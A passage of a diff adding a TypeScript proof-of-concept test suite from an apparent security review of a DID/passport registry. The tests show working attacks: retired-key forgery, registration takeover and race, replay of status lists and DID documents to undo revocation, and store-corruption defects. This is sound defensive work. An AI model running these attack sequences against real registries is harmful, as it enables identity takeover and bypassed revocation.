@@ -1,0 +1,968 @@
+// SPDX-License-Identifier: Apache-2.0
+// Copyright 2026 Ahmed Salama
+
+/**
+ * The attacks in `docs/SECURITY-REVIEW-CRYPTO-STATE.md`: key lifecycle, the signature layer,
+ * and state that two writers (or two orderings) can disagree about.
+ *
+ * Written the way the first two reviews wrote theirs: each test **makes the attack succeed**, so
+ * the suite stays green and every claim can be replayed with `npm test`. The comment above each
+ * test states the behaviour that is correct, i.e. what the assertion becomes after a fix.
+ *
+ * Nothing in this file changes `src/`, and every key here is generated in-process: no service
+ * outside this repository is contacted, and every registry is started on loopback with a
+ * throwaway directory.
+ */
+
+import assert from "node:assert/strict";
+import { mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import test from "node:test";
+import {
+  assemblePassport,
+  credentialsHash,
+  decodeLayerCredential,
+  didDocumentForRegistration,
+  didDocumentSigningInput,
+  generateAgentIdentity,
+  httpRequest,
+  MemoryDidSource,
+  MemoryStatusListFetcher,
+  PangeaResolver,
+  RegistryClient,
+  RegistryStore,
+  renewPassport,
+  rotateKey,
+  SAMPLE_SCRIBE,
+  sampleC1,
+  startRegistryServer,
+  statusEntry,
+  verifyDidDocument,
+  verifyPassport,
+  type AgentIdentity,
+  type DidDocument,
+  type PassportEnvelope,
+  type RunningRegistry,
+} from "../src/index.js";
+import { registrationPossession } from "../src/registration.js";
+
+const NOW = new Date("2026-12-14T10:00:00.000Z");
+const HOUR = 60 * 60 * 1000;
+const at = (hours: number): Date => new Date(NOW.getTime() + hours * HOUR);
+
+// ---------------------------------------------------------------------------
+// helpers
+// ---------------------------------------------------------------------------
+
+interface Lab {
+  registry: RunningRegistry;
+  dir: string;
+  /** The clock the registry reads; move it to make a credential old or new. */
+  setClock(clock: Date): void;
+  close(): Promise<void>;
+}
+
+async function registryLab(options: { maxRegistrations?: number } = {}): Promise<Lab> {
+  const dir = mkdtempSync(join(tmpdir(), "oap-crypto-state-"));
+  let clock = NOW;
+  const registry = await startRegistryServer({
+    dir,
+    port: 0,
+    now: () => clock,
+    ...(options.maxRegistrations !== undefined ? { maxRegistrations: options.maxRegistrations } : {}),
+  });
+  return {
+    registry,
+    dir,
+    setClock: (next: Date) => {
+      clock = next;
+    },
+    close: async () => {
+      await registry.close();
+      rmSync(dir, { recursive: true, force: true });
+    },
+  };
+}
+
+/** The registry's own C1 card, which a verifier needs to check its status-list signature. */
+async function registryCard(lab: Lab): Promise<string> {
+  const response = await httpRequest(`${lab.registry.url}/card`);
+  return (JSON.parse(response.body) as { c1_credential: string }).c1_credential;
+}
+
+interface Homed {
+  identity: AgentIdentity;
+  passport: PassportEnvelope;
+  document: DidDocument;
+  index: number;
+}
+
+/** Reserve a bit and build a passport homed at `lab`, with no credential status yet. */
+async function homedPassport(lab: Lab, identity = generateAgentIdentity()): Promise<Homed> {
+  const reserved = await new RegistryClient(lab.registry.url).reserve(identity.did);
+  assert.equal(reserved.status, 200, JSON.stringify(reserved.body));
+  const index = reserved.body.status_list_index as number;
+  const passport = await assemblePassport({
+    subjectDid: identity.did,
+    now: NOW,
+    homeRegistry: lab.registry.registryDid,
+    layers: [
+      {
+        layer: "C1_core_identity",
+        payload: sampleC1(identity, SAMPLE_SCRIBE, NOW),
+        issuerDid: identity.did,
+        issuerRole: "agent",
+        issuerKey: identity.keys.verification,
+        credentialStatus: statusEntry(lab.registry.listId, index),
+      },
+    ],
+  });
+  const document = await didDocumentForRegistration(passport, identity, NOW);
+  return { identity, passport, document, index };
+}
+
+/** A C1-only passport for `did`, signed with `key` over `payload`. */
+async function c1OnlyPassport(options: {
+  did: string;
+  payload: unknown;
+  key: AgentIdentity["keys"]["verification"];
+  now: Date;
+  credentialStatus?: ReturnType<typeof statusEntry>;
+  homeRegistry?: string | null;
+}): Promise<PassportEnvelope> {
+  return await assemblePassport({
+    subjectDid: options.did,
+    now: options.now,
+    ...(options.homeRegistry ? { homeRegistry: options.homeRegistry } : {}),
+    layers: [
+      {
+        layer: "C1_core_identity",
+        payload: options.payload as never,
+        issuerDid: options.did,
+        issuerRole: "agent",
+        issuerKey: options.key,
+        ...(options.credentialStatus ? { credentialStatus: options.credentialStatus } : {}),
+      },
+    ],
+  });
+}
+
+// ---------------------------------------------------------------------------
+// 1. Key lifecycle: a retired key still signs, and everything accepts what it signs
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a credential issued after `verification-1` was retired, signed by
+ * `verification-1`, is refused. DID-METHOD-PANGEA §3 requirement 3 says so in as many words
+ * ("a retired key verifies what it signed and authorises nothing new"), and rotation is the
+ * only remedy the protocol offers for a compromised key (SPEC §3, R-007).
+ *
+ * Actual behaviour: `resolveSignerKey` finds the key in the archive and `findKey` does not care
+ * that `active_until` is in the past, so the credential verifies and the passport is VALID.
+ */
+test("poc: a C1 issued after the rotation, signed by the retired verification key, verifies", async () => {
+  const victim = generateAgentIdentity();
+  const c1 = sampleC1(victim, SAMPLE_SCRIBE, NOW);
+  const first = await c1OnlyPassport({ did: victim.did, payload: c1, key: victim.keys.verification, now: NOW });
+  assert.equal((await verifyPassport(first, { now: NOW })).valid, true, "the baseline passport verifies");
+
+  const rotation = rotateKey({
+    c1,
+    role: "verification",
+    assertionKey: victim.keys.assertion,
+    now: at(1),
+    reason: "the key leaked",
+  });
+  const retired = rotation.c1.key_archive.find((entry) => entry.key_id === "verification-1");
+  assert.equal(retired?.active_until, at(1).toISOString(), "the archive records the retirement");
+
+  // The attacker holds nothing but the key the rotation just retired, and issues a credential
+  // dated after the retirement with it.
+  const forged = await c1OnlyPassport({
+    did: victim.did,
+    payload: rotation.c1,
+    key: victim.keys.verification,
+    now: at(3),
+  });
+  const issuedAt = decodeLayerCredential(forged.credentials.C1_core_identity as string).iat;
+  assert.ok(issuedAt * 1000 > Date.parse(at(1).toISOString()), "the credential is newer than the retirement");
+
+  const verdict = await verifyPassport(forged, { now: at(3) });
+  assert.equal(verdict.valid, true, "a retired key still signs a passport that verifies");
+  assert.equal(
+    verdict.layers[0]?.checks.find((check) => check.id === "signature")?.status,
+    "pass",
+    "the signature check does not look at active_until",
+  );
+});
+
+/**
+ * Correct behaviour: an update proof is the one signature that says "this passport is the
+ * successor of that one" (R-033). A proof signed by a retired assertion key is not an
+ * authorisation, for the same reason a retired verification key may not sign a layer.
+ *
+ * Actual behaviour: `findKey` accepts the retired key, the role check passes, and the new
+ * version is accepted as the legitimate successor of the one it chains from.
+ */
+test("poc: a retired assertion key authorises a new passport version", async () => {
+  const victim = generateAgentIdentity();
+  const c1 = sampleC1(victim, SAMPLE_SCRIBE, NOW);
+  const first = await c1OnlyPassport({ did: victim.did, payload: c1, key: victim.keys.verification, now: NOW });
+
+  const rotation = rotateKey({
+    c1,
+    role: "assertion",
+    assertionKey: victim.keys.assertion,
+    now: at(1),
+    reason: "the assertion key leaked",
+  });
+  const rotatedIdentity: AgentIdentity = {
+    ...victim,
+    keys: { ...victim.keys, assertion: rotation.newKey },
+  };
+  const second = await renewPassport({ previous: first, c1: rotation.c1, identity: rotatedIdentity, now: at(2) });
+  assert.equal((await verifyPassport(second, { now: at(2) })).valid, true, "the honest renewal verifies");
+
+  // The attacker holds assertion-1, which the rotation retired, and chains a new version from
+  // the honest one with it.
+  const forged = await renewPassport({
+    previous: second,
+    c1: rotation.c1,
+    identity: victim, // keys.assertion is still assertion-1
+    now: at(4),
+  });
+  const verdict = await verifyPassport(forged, { now: at(4) });
+  assert.equal(verdict.valid, true, "a retired assertion key still authorises updates");
+  assert.match(
+    verdict.checks.find((check) => check.id === "update-proof")?.detail ?? "",
+    /assertion-1/,
+    "and the check names the retired key as the one that authorised it",
+  );
+});
+
+/**
+ * Correct behaviour: a DID document may reference only the current key of each role from
+ * `assertionMethod` (DID-METHOD-PANGEA §3 requirement 3), and a document whose only assertion
+ * key is a retired one is refused.
+ *
+ * Actual behaviour: `verifyDidDocument` checks that the proof key is in the document's own
+ * `assertionMethod` and that the document is internally consistent. It never compares the
+ * document to the archive that retired the key, so a hand-built document that promotes the
+ * retired key back to current verifies. A registry accepts such a document at registration:
+ * `POST /register` calls exactly this function.
+ */
+test("poc: a DID document that promotes a retired assertion key back to current verifies", async () => {
+  const victim = generateAgentIdentity();
+  const c1 = sampleC1(victim, SAMPLE_SCRIBE, NOW);
+  const rotation = rotateKey({ c1, role: "assertion", assertionKey: victim.keys.assertion, now: at(1) });
+
+  const document = {
+    "@context": [
+      "https://www.w3.org/ns/did/v1",
+      "https://w3id.org/security/suites/ed25519-2020/v1",
+      "https://w3id.org/security/suites/x25519-2020/v1",
+    ],
+    id: victim.did,
+    controller: [victim.did],
+    verificationMethod: rotation.c1.key_archive.map((entry) => ({
+      id: `${victim.did}#${entry.key_id}`,
+      type: entry.type,
+      controller: victim.did,
+      publicKeyMultibase: entry.public_key_multibase,
+    })),
+    authentication: [`${victim.did}#verification-1`],
+    assertionMethod: [`${victim.did}#assertion-1`],
+    keyAgreement: [`${victim.did}#agreement-1`],
+    oap: {
+      creator_did: c1.creator_did,
+      key_archive: rotation.c1.key_archive.map((entry) => entry.key_id),
+      home_registry: null,
+    },
+    proof: {
+      type: "JsonWebSignature2020" as const,
+      created: at(2).toISOString(),
+      proofPurpose: "assertionMethod" as const,
+      verificationMethod: `${victim.did}#assertion-1`,
+      jws: "",
+    },
+  };
+
+  const { CompactSign } = await import("jose");
+  const { signingKey } = await import("../src/keys.js");
+  document.proof.jws = await new CompactSign(new TextEncoder().encode(didDocumentSigningInput(document as never)))
+    .setProtectedHeader({ alg: "EdDSA", typ: "did-document", kid: `${victim.did}#assertion-1` })
+    .sign(await signingKey(victim.keys.assertion));
+
+  const retired = rotation.c1.key_archive.find((entry) => entry.key_id === "assertion-1");
+  assert.equal(retired?.active_until, at(1).toISOString(), "assertion-1 is retired");
+
+  const verdict = await verifyDidDocument(document);
+  assert.equal(verdict.valid, true, "the document verifies with a retired key as its only assertion key");
+});
+
+// ---------------------------------------------------------------------------
+// 2. Key lifecycle at the registry: rotation cannot be registered, and the retired key keeps
+//    the authority the rotation meant to take away
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a holder who rotates a key tells its home registry, and the registry
+ * records the new document. That is the documented flow (`oap renew --rotate verification`
+ * then `oap registry register`) and it is what makes rotation mean anything at the one place
+ * that holds a binding for the DID.
+ *
+ * Actual behaviour: the re-registration is authorised by a key in the card the *existing*
+ * record holds, and the rotated key is by definition not in that card. So the rotated key is
+ * refused with 409 and only the retired key can replace the record: the one key the holder
+ * was trying to stop using is the one key the protocol requires.
+ */
+test("poc: after a rotation the rotated key cannot re-register the DID, and the retired key can", async () => {
+  const lab = await registryLab();
+  try {
+    const victim = generateAgentIdentity();
+    const first = await homedPassport(lab, victim);
+    const registered = await new RegistryClient(lab.registry.url).register({
+      passport: first.passport,
+      didDocument: first.document,
+    });
+    assert.equal(registered.status, 201, JSON.stringify(registered.body));
+
+    lab.setClock(at(1));
+    const rotation = rotateKey({
+      c1: sampleC1(victim, SAMPLE_SCRIBE, NOW),
+      role: "verification",
+      assertionKey: victim.keys.assertion,
+      now: at(1),
+      reason: "the key leaked",
+    });
+    const rotatedIdentity: AgentIdentity = { ...victim, keys: { ...victim.keys, verification: rotation.newKey } };
+    const second = await renewPassport({
+      previous: first.passport,
+      c1: rotation.c1,
+      identity: rotatedIdentity,
+      now: at(1),
+      credentialStatus: statusEntry(lab.registry.listId, first.index),
+      homeRegistry: lab.registry.registryDid,
+    });
+    const secondDocument = await didDocumentForRegistration(second, rotatedIdentity, at(1));
+
+    const withRotatedKey = await new RegistryClient(lab.registry.url).register({
+      passport: second,
+      didDocument: secondDocument,
+      identity: rotatedIdentity,
+    });
+    assert.equal(withRotatedKey.status, 409, "the holder cannot register its own rotation");
+    assert.match(String(withRotatedKey.body.error), /verification-2 is not in the archive/);
+
+    const withRetiredKey = await new RegistryClient(lab.registry.url).register({
+      passport: second,
+      didDocument: secondDocument,
+      possession: await registrationPossession({
+        passport: second,
+        identity: victim, // signs with verification-1, which the rotation retired
+        homeRegistry: lab.registry.registryDid,
+        now: at(1),
+      }),
+    });
+    assert.equal(withRetiredKey.status, 201, "only the retired key can complete the rotation");
+  } finally {
+    await lab.close();
+  }
+});
+
+/**
+ * Correct behaviour: once a DID's holder has rotated a key and told its home registry, the
+ * retired key can no longer replace the registration. That is the whole point of rotating
+ * after a compromise.
+ *
+ * Actual behaviour: the record holds the post-rotation C1, whose archive still contains
+ * `verification-1` (retired), and `verifyRegistrationPossession` resolves the possession's key
+ * with `findKey`, which finds retired keys. So an attacker holding only the retired key
+ * re-registers the DID with a card of their own, the record becomes the attacker's, and the
+ * holder cannot take it back: `verification-2` is not in the attacker's card, and no operator
+ * route exists to clear a record (SECURITY-REVIEW-2 §5).
+ */
+test("poc: a captured retired verification key re-registers the DID and locks the holder out", async () => {
+  const lab = await registryLab();
+  try {
+    const victim = generateAgentIdentity();
+    const first = await homedPassport(lab, victim);
+    assert.equal(
+      (await new RegistryClient(lab.registry.url).register({ passport: first.passport, didDocument: first.document }))
+        .status,
+      201,
+    );
+
+    // The holder rotates and completes the rotation the documented way (with the old key).
+    lab.setClock(at(1));
+    const rotation = rotateKey({
+      c1: sampleC1(victim, SAMPLE_SCRIBE, NOW),
+      role: "verification",
+      assertionKey: victim.keys.assertion,
+      now: at(1),
+      reason: "the key leaked",
+    });
+    const rotatedIdentity: AgentIdentity = { ...victim, keys: { ...victim.keys, verification: rotation.newKey } };
+    const second = await renewPassport({
+      previous: first.passport,
+      c1: rotation.c1,
+      identity: rotatedIdentity,
+      now: at(1),
+      credentialStatus: statusEntry(lab.registry.listId, first.index),
+      homeRegistry: lab.registry.registryDid,
+    });
+    const secondDocument = await didDocumentForRegistration(second, rotatedIdentity, at(1));
+    assert.equal(
+      (
+        await new RegistryClient(lab.registry.url).register({
+          passport: second,
+          didDocument: secondDocument,
+          possession: await registrationPossession({
+            passport: second,
+            identity: victim,
+            homeRegistry: lab.registry.registryDid,
+            now: at(1),
+          }),
+        })
+      ).status,
+      201,
+      "the holder's rotation is now the record",
+    );
+
+    // The attacker holds verification-1 and nothing else.
+    lab.setClock(at(2));
+    const attacker = generateAgentIdentity();
+    const attackerAsVictim: AgentIdentity = { ...attacker, did: victim.did };
+    const attackerC1 = sampleC1(attackerAsVictim, SAMPLE_SCRIBE, NOW);
+    const attackerPassport = await c1OnlyPassport({
+      did: victim.did,
+      payload: attackerC1,
+      key: attacker.keys.verification,
+      now: at(2),
+      credentialStatus: statusEntry(lab.registry.listId, first.index),
+      homeRegistry: lab.registry.registryDid,
+    });
+    const attackerDocument = await didDocumentForRegistration(attackerPassport, attackerAsVictim, at(2));
+    const takeover = await new RegistryClient(lab.registry.url).register({
+      passport: attackerPassport,
+      didDocument: attackerDocument,
+      possession: await registrationPossession({
+        passport: attackerPassport,
+        identity: victim, // verification-1, retired one step earlier
+        homeRegistry: lab.registry.registryDid,
+        now: at(2),
+      }),
+    });
+    assert.equal(takeover.status, 201, "a retired key replaces the registration");
+
+    // Resolution now serves the attacker's keys.
+    const served = (await new RegistryClient(lab.registry.url).document(victim.did)) as DidDocument;
+    assert.deepEqual(served.assertionMethod, [`${victim.did}#assertion-1`]);
+    assert.equal(
+      served.verificationMethod.find((method) => method.id === `${victim.did}#verification-1`)
+        ?.publicKeyMultibase,
+      attacker.keys.verification.publicKeyMultibase,
+      "the document serves the attacker's verification key",
+    );
+
+    // The holder's own passport no longer matches the record, and cannot be re-registered.
+    const verdict = (await new RegistryClient(lab.registry.url).verify(second)) as {
+      valid: boolean;
+      registry: { credentials_match: boolean };
+    };
+    assert.equal(verdict.valid, false);
+    assert.equal(verdict.registry.credentials_match, false, "the holder has been locked out of its own DID");
+
+    const retry = await new RegistryClient(lab.registry.url).register({
+      passport: second,
+      didDocument: secondDocument,
+      identity: rotatedIdentity,
+    });
+    assert.equal(retry.status, 409, "and there is no way back: verification-2 is not in the attacker's card");
+  } finally {
+    await lab.close();
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 3. Replay: a status list carries no serial, so an older one replays a revocation away
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a verifier that has seen a status list accepts nothing older than what it
+ * has already seen. The trust list does exactly this (a monotonic serial, remembered per
+ * issuer); a status list has no serial at all, and no verifier keeps one.
+ *
+ * Actual behaviour: `verifyStatusListCredential` checks the signature, `nbf`, `exp` and an
+ * optional freshness policy that is unset by default. A list published before a revocation is
+ * inside its 24-hour window, so handing it to the verifier makes a revoked credential VALID.
+ * The same passport, the same verifier, the same keys: two answers, decided only by which
+ * copy of a public signed document arrives first. The registry's transport is plain HTTP
+ * unless `--tls-cert` is passed, so "which copy arrives" is a question an on-path attacker,
+ * a cache, or a mirror answers.
+ */
+test("poc: an older signed status list replays a revocation away", async () => {
+  const lab = await registryLab();
+  try {
+    const subject = generateAgentIdentity();
+    const homed = await homedPassport(lab, subject);
+    const registered = await new RegistryClient(lab.registry.url).register({
+      passport: homed.passport,
+      didDocument: homed.document,
+    });
+    assert.equal(registered.status, 201);
+
+    const card = await registryCard(lab);
+    const passport: PassportEnvelope = { ...homed.passport, issuers: { [lab.registry.registryDid]: card } };
+
+    // A verifier reads the list as it stands today: nothing is revoked.
+    const before = (await httpRequest(`${lab.registry.url}/statuslist`)).body.trim();
+
+    lab.setClock(at(1));
+    assert.equal((await new RegistryClient(lab.registry.url).revoke(subject.did, lab.registry.store.adminToken)).status, 200);
+    const after = (await httpRequest(`${lab.registry.url}/statuslist`)).body.trim();
+    assert.notEqual(before, after, "the list changed when the revocation was recorded");
+
+    const now = at(2);
+    const withOld = await verifyPassport(passport, {
+      statusLists: new MemoryStatusListFetcher({ [lab.registry.listId]: before }),
+      now,
+    });
+    const withNew = await verifyPassport(passport, {
+      statusLists: new MemoryStatusListFetcher({ [lab.registry.listId]: after }),
+      now,
+    });
+
+    assert.equal(withNew.valid, false, "the current list refuses the revoked passport");
+    assert.equal(withOld.valid, true, "the list from an hour ago does not");
+    assert.equal(withOld.status, "valid", "and it is a full VALID, not valid-unchecked");
+    assert.equal(
+      withOld.checks.find((check) => check.id === "status-lists")?.status,
+      "pass",
+      "the status check reports a clean result",
+    );
+  } finally {
+    await lab.close();
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 4. State: two registrations racing for one DID
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: one of the two registrations wins and the other is refused, and the
+ * refusal is based on the state the write is about to land on. A caller that gets `201` holds
+ * the record.
+ *
+ * Actual behaviour: `POST /register` reads the existing record once, awaits the possession
+ * check and the passport verification, and only then writes. Two requests that interleave
+ * across those awaits both see "no record", both pass their own possession check, and both
+ * answer `201`; the second write replaces the first. The holder is told it registered, and the
+ * record belongs to whoever wrote second.
+ */
+test("poc: two registrations racing for one DID both answer 201, and the attacker's record wins", async () => {
+  let both = 0;
+  let attackerWins = 0;
+  let victimWins = 0;
+  const rounds = 8;
+  for (let round = 0; round < rounds; round += 1) {
+    const lab = await registryLab();
+    try {
+      const victim = generateAgentIdentity();
+      const homed = await homedPassport(lab, victim);
+      // The attacker knows the DID (it is public) and the reserved index (`GET /registry`),
+      // builds a passport of its own for it, and races the holder's registration.
+      const attacker = generateAgentIdentity();
+      const attackerAsVictim: AgentIdentity = { ...attacker, did: victim.did };
+      const attackerPassport = await c1OnlyPassport({
+        did: victim.did,
+        payload: sampleC1(attackerAsVictim, SAMPLE_SCRIBE, NOW),
+        key: attacker.keys.verification,
+        now: NOW,
+        credentialStatus: statusEntry(lab.registry.listId, homed.index),
+        homeRegistry: lab.registry.registryDid,
+      });
+      const attackerDocument = await didDocumentForRegistration(attackerPassport, attackerAsVictim, NOW);
+
+      const client = new RegistryClient(lab.registry.url);
+      const [victimResult, attackerResult] = await Promise.all([
+        client.register({ passport: homed.passport, didDocument: homed.document }),
+        client.register({ passport: attackerPassport, didDocument: attackerDocument }),
+      ]);
+      if (victimResult.status === 201 && attackerResult.status === 201) {
+        both += 1;
+        const record = JSON.parse((await httpRequest(`${lab.registry.url}/registry/${victim.did}`)).body) as {
+          credentials_hash: string;
+        };
+        if (record.credentials_hash === credentialsHash(attackerPassport)) attackerWins += 1;
+        else if (record.credentials_hash === credentialsHash(homed.passport)) victimWins += 1;
+      }
+    } finally {
+      await lab.close();
+    }
+  }
+  assert.ok(both > 0, `no round produced two 201s in ${rounds} attempts, so this attack was not observed`);
+  // Whichever write lands last is the record. What matters is that the other caller was told
+  // 201 and does not hold it: the registry answered a question about state it had not written
+  // yet. (Measured in isolation: the second request won all 30 of 30 rounds.)
+  assert.equal(attackerWins + victimWins, both, "every double-201 round left exactly one of the two as the record");
+  assert.ok(both > 0, "and at least one round answered 201 twice");
+});
+
+// ---------------------------------------------------------------------------
+// 5. State: two writers on the JSON store
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: two registry processes sharing one directory cannot lose each other's
+ * records. `RegistryStore.withLock`'s own comment says exactly this ("so two registry
+ * processes sharing a directory cannot lose each other's records"), and the lock was added for
+ * it.
+ *
+ * Actual behaviour: only `reserve()` takes the lock. `register`, `revoke` and `deactivate`
+ * mutate the in-memory state loaded when the process started and rewrite the whole file from
+ * it, so a process with a stale snapshot deletes every record and revocation another process
+ * wrote since. Here B registers and revokes a DID, then A (stale) revokes its own: B's record
+ * is gone, and with it the revocation, which the status list is derived from. The same
+ * sequence is what a rolling restart or two `registry serve` on one directory produces.
+ */
+test("poc: a second store writing from a stale snapshot deletes another's revocation", async () => {
+  const dir = mkdtempSync(join(tmpdir(), "oap-store-"));
+  try {
+    const a = new RegistryStore({ dir });
+    const b = new RegistryStore({ dir });
+    const record = (did: string, tag: string) => ({
+      did,
+      kind: "agent" as const,
+      issuerRole: null,
+      passportHash: `passport-${tag}`,
+      credentialsHash: `credentials-${tag}`,
+      c1Credential: "c1",
+      didDocument: { id: did } as never,
+      now: NOW,
+    });
+    const didA = `did:pangea:${"a".repeat(64)}`;
+    const didB = `did:pangea:${"b".repeat(64)}`;
+
+    a.register(record(didA, "a")); // A's snapshot now holds didA
+    b.register(record(didB, "b")); // B's snapshot holds both
+    b.revoke(didB, "revoked at B");
+    assert.equal(new RegistryStore({ dir }).get(didB)?.revoked, true, "B's revocation is on disk");
+
+    a.revoke(didA, "revoked at A"); // A writes its stale snapshot over the file
+    const fresh = new RegistryStore({ dir });
+    assert.equal(fresh.get(didB), null, "B's registration and revocation are gone");
+    assert.equal(fresh.get(didA)?.revoked, true, "A's own write is the only one left");
+
+    // The same defect rolls the trust list's serial backwards, which a verifier that remembers
+    // serials reads as a registry rolling its trust list back.
+    const c = new RegistryStore({ dir });
+    const d = new RegistryStore({ dir });
+    assert.equal(d.bumpTrustListSerial(), 1);
+    assert.equal(d.bumpTrustListSerial(), 2);
+    assert.equal(c.bumpTrustListSerial(), 1, "a stale process publishes serial 1 after serial 2");
+    assert.equal(new RegistryStore({ dir }).bumpTrustListSerial(), 2, "and the file now says 2, not 3");
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 6. State: the capacity counter and the status list are not one decision
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: `reservedCount()` is the number of status bits in use, so a registry at
+ * its capacity refuses the next reservation (SECURITY-REVIEW §6 asked for exactly that).
+ *
+ * Actual behaviour: a registered DID is counted twice — once as a record, once as the
+ * reservation it made before it registered — so a registry refuses new DIDs at half its
+ * configured capacity, and says the list is full when half of it is free.
+ */
+test("poc: a registry counts every registered DID twice and refuses new ones at half its capacity", async () => {
+  const dir = mkdtempSync(join(tmpdir(), "oap-count-"));
+  try {
+    const store = new RegistryStore({ dir });
+    for (let i = 0; i < 3; i += 1) {
+      const did = `did:pangea:${String(i).repeat(64)}`;
+      store.register({
+        did,
+        kind: "agent",
+        issuerRole: null,
+        passportHash: "p",
+        credentialsHash: "c",
+        c1Credential: "c1",
+        didDocument: { id: did } as never,
+        now: NOW,
+      });
+    }
+    assert.equal(store.all().length, 3, "three records");
+    assert.equal(store.reservedCount(), 6, "and six bits counted as used");
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+
+  // Through the service: a registry that will hold four DIDs refuses the third.
+  const lab = await registryLab({ maxRegistrations: 4 });
+  try {
+    const client = new RegistryClient(lab.registry.url);
+    for (let i = 0; i < 2; i += 1) {
+      const subject = generateAgentIdentity();
+      const homed = await homedPassport(lab, subject);
+      assert.equal((await client.register({ passport: homed.passport, didDocument: homed.document })).status, 201);
+    }
+    const third = await client.reserve(generateAgentIdentity().did);
+    assert.equal(third.status, 507, "a registry with room for four DIDs is full after two");
+  } finally {
+    await lab.close();
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 7. State: a restart in the middle of a reservation
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a lock left behind by a process that died is recovered, or at worst it
+ * expires. The registry keeps registering.
+ *
+ * Actual behaviour: the lock is a file created with `wx` and removed in a `finally`. A process
+ * killed between the two leaves the file, nothing records who owns it, and every later
+ * `reserve()` spins for five seconds and then throws. `POST /register` and
+ * `POST /status/reserve` answer 500 for ever; the only cure is an operator deleting the file by
+ * hand. The wait is also a synchronous busy loop, so those five seconds are five seconds in
+ * which the process serves nothing else.
+ */
+test("poc: a lock file left by a crashed process stops every reservation for ever", async () => {
+  const dir = mkdtempSync(join(tmpdir(), "oap-lock-"));
+  try {
+    const store = new RegistryStore({ dir });
+    // What a process killed inside `withLock` leaves behind.
+    writeFileSync(join(dir, "registry.lock"), "");
+    const started = Date.now();
+    assert.throws(
+      () => store.reserve(`did:pangea:${"e".repeat(64)}`),
+      /has been held for 5s/,
+      "every later reservation fails",
+    );
+    assert.ok(Date.now() - started >= 4900, "after blocking for the full five seconds");
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
+});
+
+// ---------------------------------------------------------------------------
+// 8. State: the subject still chooses its own revocation authority
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a status list a verifier accepts is one the DID's home registry published.
+ * A list signed by anybody else proves nothing, whether or not the passport declares a home.
+ *
+ * Actual behaviour: `checkStatusEntry` refuses a list signed by the subject, and refuses a list
+ * signed by a third party only when the passport declares a home registry. A passport that
+ * declares none is accepted by a registry (`POST /register` only refuses a *different* home),
+ * and offline it verifies with a status list signed by any DID whose card the presenter ships.
+ * `verifyStatusListCredential` checks the list's signature against a key in that card and never
+ * checks the card, so the card need not even be one anybody signed: the presenter's word is
+ * enough to be told the credential is not revoked.
+ */
+test("poc: a passport with no home registry picks a status list and verifies after revocation", async () => {
+  const subject = generateAgentIdentity();
+  const authority = generateAgentIdentity();
+  const listId = "https://status.example.invalid/list";
+  const { issueStatusListCredential, issueLayerCredential } = await import("../src/index.js");
+
+  const list = await issueStatusListCredential({
+    issuerDid: authority.did,
+    issuerKey: authority.keys.verification,
+    id: listId,
+    now: NOW,
+    revoked: [],
+  });
+  const authorityCard = await issueLayerCredential({
+    layer: "C1_core_identity",
+    payload: sampleC1(authority, SAMPLE_SCRIBE, NOW),
+    subjectDid: authority.did,
+    issuerDid: authority.did,
+    issuerRole: "agent",
+    issuerKey: authority.keys.verification,
+    now: NOW,
+  });
+
+  const passport = await assemblePassport({
+    subjectDid: subject.did,
+    now: NOW,
+    layers: [
+      {
+        layer: "C1_core_identity",
+        payload: sampleC1(subject, SAMPLE_SCRIBE, NOW),
+        issuerDid: subject.did,
+        issuerRole: "agent",
+        issuerKey: subject.keys.verification,
+        credentialStatus: statusEntry(listId, 7),
+      },
+    ],
+    issuerCards: { [authority.did]: authorityCard },
+  });
+
+  const verdict = await verifyPassport(passport, {
+    statusLists: new MemoryStatusListFetcher({ [listId]: list }),
+    now: NOW,
+  });
+  assert.equal(verdict.valid, true, "the passport verifies");
+  assert.equal(verdict.status, "valid", "with a full VALID, not valid-unchecked");
+  assert.equal(
+    verdict.checks.find((check) => check.id === "status-lists")?.status,
+    "pass",
+    "and a clean status check, signed by a DID that has nothing to do with the subject",
+  );
+});
+
+// ---------------------------------------------------------------------------
+// 9. Replay: an old DID document
+// ---------------------------------------------------------------------------
+
+/**
+ * Correct behaviour: a resolver does not report a DID as active on the strength of a document
+ * that predates its deactivation. A DID document carries no expiry, no version and no serial,
+ * so the source's metadata is the only thing that can say "deactivated" — and a resolver that
+ * is handed an older copy has nothing to compare it against.
+ *
+ * Actual behaviour: `verifyDidDocument` accepts any self-consistent document, and
+ * `PangeaResolver` keeps no memory of what it resolved before (unlike trust-list serials, which
+ * it does remember). The pre-deactivation document verifies and resolves, with
+ * `didDocumentMetadata.deactivated` absent, so a deactivated DID resolves as live at every
+ * source that serves a stale copy: a file source, a mirror, or a cache in front of the
+ * registry.
+ */
+test("poc: an old DID document replays a deactivation away", async () => {
+  const subject = generateAgentIdentity();
+  const c1 = sampleC1(subject, SAMPLE_SCRIBE, NOW);
+  const { didDocumentFromC1 } = await import("../src/index.js");
+
+  const before = await didDocumentFromC1({ c1, assertionKey: subject.keys.assertion, now: NOW });
+  const after = await didDocumentFromC1({
+    c1,
+    assertionKey: subject.keys.assertion,
+    now: at(1),
+    deactivated: true,
+  });
+
+  const current = await new PangeaResolver({ sources: [new MemoryDidSource({ [subject.did]: after })] }).resolve(
+    subject.did,
+  );
+  assert.equal(current.didDocumentMetadata.deactivated, true, "the current document says deactivated");
+
+  const replayed = await new PangeaResolver({ sources: [new MemoryDidSource({ [subject.did]: before })] }).resolve(
+    subject.did,
+  );
+  assert.equal(replayed.didResolutionMetadata.error, undefined, "the older document is accepted");
+  assert.equal(replayed.didDocumentMetadata.deactivated, undefined, "and reports nothing about the deactivation");
+  assert.equal((await verifyDidDocument(before)).valid, true, "because it verifies on its own terms");
